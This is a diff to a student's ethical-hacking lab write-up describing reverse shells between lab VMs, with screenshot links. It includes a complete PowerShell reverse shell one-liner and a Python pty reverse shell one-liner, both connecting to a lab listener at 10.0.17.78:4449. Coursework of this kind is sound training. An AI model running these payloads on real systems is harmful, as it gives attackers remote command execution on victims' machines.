@@ -37,7 +37,16 @@ After this command has been run we run the next command to connect to our listen
 
 * powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.78,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 
-Once this command has run, you go back to your Kali VM and there should be a stable connection made between the 2 VM's.
+Once this command has run, you go back to your Kali VM and there should be a stable connection made between the 2 VM's. As shown as below:
 
-python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.78',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
+![image](https://github.com/Berrym-tech/Ethical-Hacking-SEC-335/assets/71224774/879a925c-d3aa-4263-ba47-75b1ce65b094)
+
+After this is complete we tested a python3 command to make a connection between a linux vm that we knew about. For this I chose the Rocky VM we used for LAB 8.1 Weevely. You first have to login using your cyber.local credentials and after you login you need to start a listening connection on port 4449 on 1 of your Kali Terminals. Once this is running, use the kali terminal that you logged into the Rocky VM with and run the command shown below:
+
+* python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.78',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
+
+This command create a connection between the 2 Vm's as shown as below:
+
+![image](https://github.com/Berrym-tech/Ethical-Hacking-SEC-335/assets/71224774/9341ac98-1c51-4740-be20-33ffc1b7dcbd)
+
 # Reflection
